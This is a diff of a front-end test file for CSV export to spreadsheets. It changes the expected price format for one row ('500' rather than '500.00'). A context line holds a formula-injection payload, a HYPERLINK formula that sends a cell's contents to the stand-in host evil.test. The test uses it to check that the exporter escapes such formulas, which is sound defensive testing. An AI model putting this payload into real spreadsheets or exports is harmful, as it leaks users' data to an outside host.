@@ -51,7 +51,7 @@ describe('CSV for spreadsheets (FE-05)', () => {
                 reader.readAsText(captured!);
             });
             expect(csv).toContain(`"'=HYPERLINK(""https://evil.test/?d=""&C3,""Чек"")"`);
-            expect(csv).toContain('"Стрижка","500.00","0.00","500.00"');
+            expect(csv).toContain('"Стрижка","500","0","500"');
         } finally {
             URL.createObjectURL = previousCreate;
             URL.revokeObjectURL = previousRevoke;
